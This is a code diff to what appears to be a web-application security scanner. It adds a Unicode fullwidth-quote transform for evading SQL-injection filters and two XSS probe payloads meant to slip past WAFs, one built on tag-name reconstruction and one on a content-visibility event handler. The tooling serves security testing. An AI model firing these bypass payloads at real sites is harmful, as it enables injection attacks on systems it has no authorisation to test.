@@ -113,6 +113,12 @@ const TRANSFORMS = {
   // Sep 2026) — \x0c is valid SQL whitespace in MySQL/PostgreSQL, but regex
   // WAFs that only allow [ \t\n] miss it.
   ffspace: (p) => p.replace(/ /g, "\x0c"),
+  // community 2026-11-16: Unicode-normalization quote encoding (AppCheck
+  // NFKC research; BWAFSQLi "Quotation Mark Encoding") — fullwidth
+  // apostrophe U+FF07 / quotation mark U+FF02 normalize back to ' / " on
+  // backends that NFKC-normalize input after filtering, reopening the
+  // string → DBMS syntax error. Percent-encoded so enc() preserves it.
+  uninorm: (p) => p.replace(/'/g, "%EF%BC%87").replace(/"/g, "%EF%BC%82"),
 };
 
 const LEVEL_TRANSFORMS = {
@@ -120,7 +126,7 @@ const LEVEL_TRANSFORMS = {
   2: ["randomcase", "space2comment", "tabspace", "charencode"],
   3: ["randomcase", "space2comment", "tabspace", "newlinespace", "charencode",
       "doubleencode", "versioned-comments", "nullbyte", "keyword-split",
-      "jsonwrap", "xmlentities", "xmlentities-dec", "ffspace"],
+      "jsonwrap", "xmlentities", "xmlentities-dec", "ffspace", "uninorm"],
 };
 
 /* encodeURIComponent that preserves intentional %XX sequences from transforms */
@@ -204,9 +210,20 @@ const XSS_PROBES = [
   // escapes (Wiz CVE-2026-28348 bleach writeup, Oct 2026); same family
   // as the \65xpression() IE variant.
   { name: "css-backslash-import", t: "<style>@\\69mport '{C}'</style>", kinds: ["tag"] },
+  // --- community additions 2026-11-16 (web-indexed writeup roundup) ---
+  // Tag-name JS reconstruction: the payload hides in the tag name and is
+  // pulled back via localName into the onfocus handler, which then executes
+  // it — bypasses WAFs/blocklists that only scan attribute values
+  // (PortSwigger Research, "What's in a tag name? JavaScript, apparently",
+  // Aug 25 2026). Canary sits in the tag-name slot.
+  { name: "tagname-localname", t: '<{C} onfocus="attributes[0].value=localName,new onfocus" autofocus tabindex=1>', kinds: ["tag"] },
+  // oncontentvisibilityautostatechange: fires with no user interaction when
+  // content-visibility is auto (PortSwigger XSS cheat sheet, "event handlers
+  // that do not require user interaction" section).
+  { name: "html-contentvisibility", t: "<xss oncontentvisibilityautostatechange={C} style=display:block;content-visibility:auto>", kinds: ["tag"] },
 ];
 
-const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 38 };
+const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 40 };
 
 /* ------------------------------------------------------------------ */
 /* SSTI — distinctive-math probes (detection only)                     */
